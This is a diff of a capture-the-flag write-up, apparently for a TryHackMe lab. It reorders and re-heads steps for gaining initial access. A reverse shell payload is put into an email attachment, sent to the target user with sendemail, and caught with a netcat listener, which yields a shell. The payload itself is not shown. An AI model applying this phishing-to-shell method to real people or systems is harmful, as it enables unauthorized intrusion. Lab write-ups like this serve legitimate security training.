@@ -164,9 +164,17 @@ man sendEmail | grep "\-a"
 * `-a FILE` : File attachment(s)
 * `-o tls=no` : Disable TLS encryption
 
----
+## 📸 Proof of Concept (PoC):
 
-### Step 2: Initial Email Delivery Attempt
+
+
+### Step 2: Modify the Attachment File
+Open and edit the `application` file using `nano` to include the reverse shell payload:
+```bash
+nano application
+```
+
+### Step 3: Initial Email Delivery Attempt
 Send the email with the `application` attachment to the target user:
 
 ```bash
@@ -178,16 +186,7 @@ sendemail -t hakanbey@uranium.thm -f attacker@uranium.thm -s 10.49.162.162 -u "I
 Dec 26 15:39:06 kali sendemail: Email was sent successfully!
 ```
 
----
-
-### Step 3: Modify the Attachment File
-Open and edit the `application` file using `nano` to include the reverse shell payload:
-
-```bash
-nano application
-```
-
----
+## 📸 Proof of Concept (PoC):
 
 ### Step 4: Start a Netcat Listener
 Start a listener on port `1234` to catch the incoming reverse shell connection:
@@ -210,8 +209,9 @@ bash: no job control in this shell
 hakanbey@uranium:~\$
 ```
 
+## 📸 Proof of Concept (PoC):
 
----
+
 
 ## 3. Lateral Movement (`hakanbey` → `kral4`)
 
